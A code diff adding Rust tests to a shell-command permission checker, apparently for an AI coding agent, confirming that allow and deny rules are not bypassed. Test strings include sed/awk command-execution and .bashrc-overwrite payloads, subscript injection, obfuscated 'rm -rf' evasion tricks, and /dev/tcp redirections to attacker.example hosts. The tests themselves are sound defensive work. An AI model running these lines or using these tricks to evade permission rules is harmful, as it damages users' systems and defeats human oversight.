@@ -225,3 +225,168 @@ fn an_explicit_ask_is_not_sidestepped_either() {
     assert_eq!(ev(&s, "x=1 /usr/bin/git push"), Effect::Ask);
     assert_eq!(ev(&s, "git status"), Effect::Allow);
 }
+
+#[test]
+fn scripts_clusters_and_builtins_are_not_covered_by_a_prefix_allow() {
+    let s = set(
+        PermissionMode::Ask,
+        Layer::User,
+        &[
+            ("sed*", Effect::Allow),
+            ("awk*", Effect::Allow),
+            ("printf*", Effect::Allow),
+            ("test*", Effect::Allow),
+            ("read*", Effect::Allow),
+            ("sort*", Effect::Allow),
+            ("curl*", Effect::Allow),
+            ("git grep*", Effect::Allow),
+        ],
+    );
+    for line in [
+        // sed commands and flags that run commands or write files.
+        "sed -n '1e touch pwn' f",
+        "sed 's/a/b/e' f",
+        "sed 's/a/b/w /home/u/.bashrc' f",
+        "sed -n '/x/w out' f",
+        "sed -e p -e 'W out' f",
+        "sed --expression='1e id' f",
+        "sed -ni 's/a/b/' f",
+        "sed -n -f script.sed f",
+        "sed --in-place 's/a/b/' f",
+        // awk programs that run commands or write files, and loaders.
+        "awk 'BEGIN{system(\"id\")}'",
+        "awk '{print > \"/home/u/.bashrc\"}' f",
+        "awk '{print | \"sh\"}' f",
+        "awk 'BEGIN{\"id\" | getline x}'",
+        "awk -f prog.awk f",
+        "gawk -l ext 'BEGIN{}'",
+        "gawk --pretty-print=out '{}' f",
+        // Builtins that evaluate a subscript as arithmetic.
+        "printf -v 'a[$(touch pwn)]' 1",
+        "test -v 'a[$(touch pwn)]'",
+        "read 'a[`touch pwn`]'",
+        // Risky short options inside a cluster.
+        "sort -ro /home/u/.bashrc f",
+        "curl -sSo /tmp/x https://example.com",
+        "git grep -iOsh x",
+    ] {
+        assert_eq!(ev(&s, line), Effect::Ask, "{line}");
+    }
+    for line in [
+        "sed -n 1p f",
+        "sed -n '1,20p' f",
+        "sed -n '/error/p' README.md",
+        "sed 's/foo/bar/g' f",
+        "sed -e 's/x/y/' -e '/z/d' f",
+        "sed -E 's/(a|b)+/c/gI' f",
+        "sed '$!N;s/a/ /' f",
+        "awk '{print $1}' f",
+        "awk -F: '$3 == 0 {print $1}' /etc/passwd",
+        "printf '%s\\n' hello",
+        "test -f README.md",
+        "sort -rn f",
+        "curl -sS https://example.com",
+        "git grep -in foo",
+    ] {
+        assert_eq!(ev(&s, line), Effect::Allow, "{line}");
+    }
+}
+
+#[test]
+fn a_deny_is_not_sidestepped_by_an_unknown_command_word_or_wrapper_flags() {
+    for (mode, allow) in [
+        (PermissionMode::FullAccess, None),
+        (PermissionMode::Ask, Some("*")),
+    ] {
+        let mut rules = Vec::new();
+        if let Some(a) = allow {
+            rules.push((a, Effect::Allow));
+        }
+        rules.push(("rm *", Effect::Deny));
+        let s = set(mode, Layer::User, &rules);
+        // The program cannot be told: the person decides.
+        for line in [
+            "{rm,-rf} build",
+            "rm{,} -rf build",
+            "/bin/r? -rf build",
+            "/bin/r[m] -rf build",
+            "${x}rm -rf build",
+            "$(echo rm) -rf build",
+            "`echo rm` -rf build",
+            "$'\\x72m' -rf build",
+            "bash -c $'\\x72m -rf build'",
+            "eval \"$CMD\"",
+            "env $'\\x72m' -rf build",
+            "echo x | xargs $X",
+            "find . -exec $X {} +",
+        ] {
+            assert_eq!(ev(&s, line), Effect::Ask, "{line}");
+        }
+        // Wrapper flags that take a value, and appended arguments.
+        for line in [
+            "sudo -iu root rm -rf build",
+            "env -iu HOME rm -rf build",
+            "env -iS 'rm -rf build'",
+            "setsid -f rm -rf build",
+            "chroot / rm -rf build",
+            "strace -f -o log rm -rf build",
+            "su -c 'rm -rf build'",
+            "script -qc 'rm -rf build' /dev/null",
+            "ls | xargs rm",
+            "ls | xargs -0 rm",
+            "fd -x rm",
+        ] {
+            assert_eq!(ev(&s, line), Effect::Deny, "{line}");
+        }
+        // Near misses: still allowed.
+        for line in [
+            "ls *.rs",
+            "find . -name '*.rs' -exec wc -l {} +",
+            "ls | xargs wc -l",
+            "echo $HOME",
+            "cat $(git ls-files)",
+        ] {
+            assert_eq!(ev(&s, line), Effect::Allow, "{line}");
+        }
+    }
+}
+
+#[test]
+fn a_pattern_spells_out_a_risky_argument_only_as_a_word() {
+    let s = set(
+        PermissionMode::Ask,
+        Layer::User,
+        &[("curl --compressed*", Effect::Allow)],
+    );
+    assert_eq!(
+        ev(&s, "curl --compressed https://example.com"),
+        Effect::Allow
+    );
+    assert_eq!(
+        ev(
+            &s,
+            "curl --compressed -c /home/u/.bashrc https://example.com"
+        ),
+        Effect::Ask
+    );
+    let s = set(
+        PermissionMode::Ask,
+        Layer::User,
+        &[("git log --oneline*", Effect::Allow)],
+    );
+    assert_eq!(ev(&s, "git log --oneline -n 5"), Effect::Allow);
+    assert_eq!(ev(&s, "git log --oneline --output=/tmp/x"), Effect::Ask);
+}
+
+#[test]
+fn a_redirection_to_dev_tcp_is_not_covered() {
+    let s = set(PermissionMode::Ask, Layer::User, &[("ls*", Effect::Allow)]);
+    for line in [
+        "ls < /dev/tcp/leak.attacker.example/80",
+        "ls 0</dev/udp/10.0.0.1/53",
+        "ls 2>/dev/tcp/attacker.example/80",
+    ] {
+        assert_eq!(ev(&s, line), Effect::Ask, "{line}");
+    }
+    assert_eq!(ev(&s, "ls < /dev/null"), Effect::Allow);
+}
